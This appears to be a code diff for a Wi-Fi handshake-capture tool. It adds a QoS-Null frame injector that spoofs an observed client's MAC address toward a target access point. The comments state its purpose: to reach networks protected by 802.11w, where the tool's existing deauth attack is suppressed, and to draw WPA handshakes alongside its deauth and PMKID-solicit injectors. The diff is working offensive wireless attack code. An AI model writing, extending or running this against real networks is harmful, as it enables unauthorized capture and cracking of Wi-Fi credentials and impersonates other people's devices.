@@ -107,6 +107,7 @@ void HuntEngine::doStartCapturing(uint32_t nowMs) {
                 ap.pmfRequired,
                 deauthArmed_,
                 solicitArmed_,
+                qosNullArmed_,
                 priorFailures(ap.bssid),
             };
             const int16_t s = scoreTarget(in);
@@ -129,12 +130,22 @@ void HuntEngine::doStartCapturing(uint32_t nowMs) {
             capturingSsid_[sizeof(capturingSsid_) - 1] = '\0';
             capturingRssi_ = target.rssi;  // discovery RSSI for the HUD signal bucket (ADR-0116 #5); app task.
             capturingPmfRequired_ = target.pmfRequired;  // suppress deauth on a PMF-Required AP (ADR-0126); app task.
+            // Copy one observed client MAC to spoof for QoS-Null stimulation (ADR-0132), app task under the
+            // §4 #11 settle — the registry is not written during Capturing, so the MAC is stable. A clientless
+            // target has none (nullptr), so QoS-Null no-ops for it (mechanism (3) needs a real client).
+            if (const uint8_t* client = registry_.observedClient(chosen)) {
+                std::memcpy(capturingClientMac_, client, sizeof(capturingClientMac_));
+                capturingHasClient_ = true;
+            } else {
+                capturingHasClient_ = false;
+            }
             activeSink_.store(&handshakeConsumer_, std::memory_order_release);
             phase_ = Phase::Capturing;
             phaseDeadlineMs_ = nowMs + config_.captureWindowMs;
             deauthDueMs_ = nowMs;   // armed: fire the first deauth burst on the first Capturing tick.
             solicitDueMs_ = nowMs;  // armed: fire the first solicit auth on the first Capturing tick.
             solicitAssocPending_ = false;  // no assoc half-way through a burst across a retarget.
+            qosNullDueMs_ = nowMs;  // armed: fire the first QoS-Null burst on the first Capturing tick.
             return;
         }
         // Radio rejected this target's channel — never capture off-channel; it is marked attempted, so loop
@@ -250,8 +261,9 @@ void HuntEngine::tick(uint32_t nowMs) {
             } else {
                 // Still capturing this target: the two armed injectors run in parallel (ADR-0110 #2), each
                 // a no-op unless its arm is set and a transmitter is present.
-                maybeTransmitDeauth(nowMs);   // force reassociation to draw a 4-way (or a deauth-forced M1).
-                maybeTransmitSolicit(nowMs);  // impersonate a station to draw a PMKID M1 with no client.
+                maybeTransmitDeauth(nowMs);    // force reassociation to draw a 4-way (or a deauth-forced M1).
+                maybeTransmitSolicit(nowMs);   // impersonate a station to draw a PMKID M1 with no client.
+                maybeTransmitQosNull(nowMs);   // nudge an observed client via PWR_MGT toggling (PMF-exempt).
             }
             return;
         }
@@ -391,6 +403,36 @@ void HuntEngine::transmitSolicitFrame(const uint8_t* frame, uint16_t len) {
         ++solicitTxOk_;
     } else {
         ++solicitTxFail_;
+    }
+}
+
+void HuntEngine::maybeTransmitQosNull(uint32_t nowMs) {
+    // No raw-TX path, QoS-Null disarmed, or no client to impersonate (mechanism (3) needs a real associated
+    // client, ADR-0132). NOT gated on capturingPmfRequired_: a QoS-Null is a data frame 802.11w does not
+    // protect, so reaching a PMF-Required AP is the whole point — unlike the deauth suppression (ADR-0126).
+    if (transmitter_ == nullptr || !qosNullArmed_ || !capturingHasClient_) return;
+    if (!reached(nowMs, qosNullDueMs_)) return;  // within the cadence gap between bursts.
+    // One burst: qosNullBurstFrames frames back-to-back (no inter-frame sleep, so sub-millisecond inline —
+    // the loop must not block, ADR-0093 #41), PWR_MGT alternating 1 (buffer) then 0 (flush) so an even
+    // burst leaves the AP flushing, the sequence number incrementing per frame to mimic a live station.
+    for (uint8_t i = 0; i < config_.qosNullBurstFrames; ++i) {
+        transmitQosNullFrame(/*pwrMgt=*/(i % 2) == 0);
+    }
+    qosNullDueMs_ = nowMs + config_.qosNullIntervalMs;
+}
+
+void HuntEngine::transmitQosNullFrame(bool pwrMgt) {
+    // Reached only from the Capturing branch, so the collector's target IS the parked AP: addr1/addr3 = the
+    // AP BSSID, addr2 = the observed client MAC copied at retarget (the station we impersonate).
+    const uint8_t* bssid = collector_.handshake().bssid;
+    uint8_t frame[kQosNullFrameLen];
+    const size_t len = buildQosNullFrame(frame, sizeof(frame), bssid, capturingClientMac_, pwrMgt, qosNullSeq_);
+    ++qosNullSeq_;  // advance the stream even on a build failure, so a spoofed station never reuses a number.
+    // A build failure (len 0) is a transmit failure, never a silent skip (§3).
+    if (len != 0 && transmitter_->transmit(frame, static_cast<uint16_t>(len))) {
+        ++qosNullTxOk_;
+    } else {
+        ++qosNullTxFail_;
     }
 }
 
